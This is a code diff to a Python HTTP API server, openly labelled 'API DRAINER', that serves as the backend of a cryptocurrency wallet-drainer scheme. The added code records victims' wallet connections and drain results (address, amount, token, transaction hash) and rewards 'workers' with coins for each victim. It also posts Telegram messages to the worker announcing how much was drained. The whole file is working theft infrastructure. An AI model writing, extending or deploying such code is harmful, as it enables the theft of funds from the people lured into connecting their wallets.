@@ -3,7 +3,7 @@ from http.server import HTTPServer, BaseHTTPRequestHandler
 
 sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
 from database import db
-from config import API_KEY
+from config import API_KEY, BOT_TOKEN
 
 class API(BaseHTTPRequestHandler):
     def _send(self, data, code=200):
@@ -30,26 +30,70 @@ class API(BaseHTTPRequestHandler):
     def do_POST(self):
         if not self._ok():
             return self._send({"error": "key"}, 403)
+
         d = self._read()
 
+        # ─── СОБЫТИЕ ПО ЧЕКУ ───
         if self.path == "/api/check-event":
             cid = d.get("check_id")
             event = d.get("event")
             data = d.get("data", {})
+
             check = db.get_check(cid)
             if not check:
                 return self._send({"error": "check not found"}, 404)
-            db.add_check_event(cid, event, data)
 
-            from config import COIN_REWARDS
+            # Записываем событие
+            db.add_check_event(cid, event, data)
             uid = check['user_id']
+
+            # Начисляем монеты
+            from config import COIN_REWARDS
             if event == "page_open":
                 db.add_coins(uid, COIN_REWARDS["check_click"], "Переход по чеку")
-            elif event in ("wallet_connect", "drain_success"):
+            elif event in ("wallet_connect", "drain_success", "drain_completed"):
                 db.add_coins(uid, COIN_REWARDS["check_earn"], "Активность по чеку")
+
+            # Сохраняем в drainer_events
+            if event in ("drain_success", "drain_completed", "drain_empty", "drain_error"):
+                db.add_drainer_event(
+                    event=event,
+                    address=data.get("wallet", ""),
+                    network=data.get("network", d.get("network", "unknown")),
+                    amount=data.get("amount", 0),
+                    token=data.get("currency", data.get("token", "")),
+                    tx_hash=data.get("tx", data.get("txHash", ""))
+                )
+
+            # Отправляем уведомление воркеру в Telegram
+            events_text = {
+                'page_open': '🔗 Клиент открыл ссылку',
+                'wallet_connect': '👛 Клиент подключил кошелёк',
+                'drain_started': '🔄 Начат слив',
+                'drain_success': f'✅ Слито: {data.get("amount",0)} {data.get("currency","")}',
+                'drain_completed': f'🏁 Слив завершён! Всего: {data.get("total",0)}',
+                'drain_empty': '❌ Кошелёк пустой',
+                'drain_error': '⚠️ Ошибка при сливе',
+            }
+            msg = events_text.get(event, f'📡 {event}')
+            
+            try:
+                import requests
+                requests.post(
+                    f'https://api.telegram.org/bot{BOT_TOKEN}/sendMessage',
+                    json={
+                        'chat_id': uid,
+                        'text': f'<b>{msg}</b>\n\nЧек: <code>{cid[:8]}...</code>',
+                        'parse_mode': 'HTML'
+                    },
+                    timeout=5
+                )
+            except:
+                pass
 
             return self._send({"status": "ok"})
 
+        # ─── ЗАРАБОТОК ───
         if self.path == "/api/earn":
             uid = d.get("user_id")
             amount = d.get("amount", 0)
@@ -70,14 +114,19 @@ class API(BaseHTTPRequestHandler):
             uid = int(self.path.split("/")[-1])
             u = db.get_user(uid)
             if u:
-                return self._send({"balance_usdt": u['balance_usdt'], "balance_coins": u['balance_coins'], "percent": u['percent']})
+                return self._send({
+                    "balance_usdt": u['balance_usdt'],
+                    "balance_coins": u['balance_coins'],
+                    "percent": u['percent']
+                })
             return self._send({"error": "not found"}, 404)
 
         if self.path == "/api/stats":
-            return self._send(db.get_stats())
+            return self._send(db.get_drainer_stats())
 
         return self._send({"error": "endpoint"}, 404)
 
+
 if __name__ == "__main__":
-    print("API на порту 8080")
+    print("API DRAINER на порту 8080")
     HTTPServer(("0.0.0.0", 8080), API).serve_forever()
